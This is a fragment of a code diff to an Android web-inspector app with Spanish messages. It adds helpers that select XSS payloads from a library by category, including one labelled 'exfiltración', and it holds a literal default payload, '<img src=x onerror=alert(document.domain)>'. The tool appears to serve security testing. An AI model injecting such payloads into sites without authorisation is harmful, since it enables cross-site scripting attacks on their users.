+        java.util.ArrayList<String> out = new java.util.ArrayList<>();
+        for (String[] row : XSS_LIBRARY) if (!out.contains(row[0])) out.add(row[0]);
+        return out;
+    }
+
+    private java.util.ArrayList<String[]> xssLibraryByCategory(String category) {
+        java.util.ArrayList<String[]> out = new java.util.ArrayList<>();
+        for (String[] row : XSS_LIBRARY) if (row[0].equals(category)) out.add(row);
+        return out;
+    }
+
+    private java.util.ArrayList<String> xssLibraryAlertPayloads() {
+        java.util.ArrayList<String> out = new java.util.ArrayList<>();
+        for (String[] row : XSS_LIBRARY) if (!row[1].startsWith("exfiltración")) out.add(row[2]);
+        return out;
+    }
+
+    private String firstLibraryPayload(String category) {
+        for (String[] row : XSS_LIBRARY) if (row[0].equals(category)) return row[2];
+        return "<img src=x onerror=alert(document.domain)>";
+    }
+
     private void analyzeJsBundles() {
         String js = "JSON.stringify((function(){"
                 + "var list = performance.getEntriesByType('resource').filter(function(e){"
@@ -2513,9 +3301,6 @@ public class MainActivity extends Activity {
             cookies.flush();
             runOnUiThread(() -> { webView.reload(); Toast.makeText(this, "Datos locales y cookies accesibles del sitio borrados", Toast.LENGTH_SHORT).show(); addConsole("INFO", "Datos del sitio borrados: " + host, "inspector"); });
         });
-    }
-    private void showPerformance() {
-        webView.evaluateJavascript("JSON.stringify((function(){var n=performance.getEntriesByType('navigation')[0];return n?{url:location.href,loadMs:Math.round(n.loadEventEnd),domContentLoadedMs:Math.round(n.domContentLoadedEventEnd),transferBytes:n.transferSize}: {url:location.href,loadMs:Math.round(performance.now())}})())", value -> showResult("Rendimiento de página", unquote(value)));
     }
     private String unquote(String value) {
         if (value == null) return "(sin datos)";
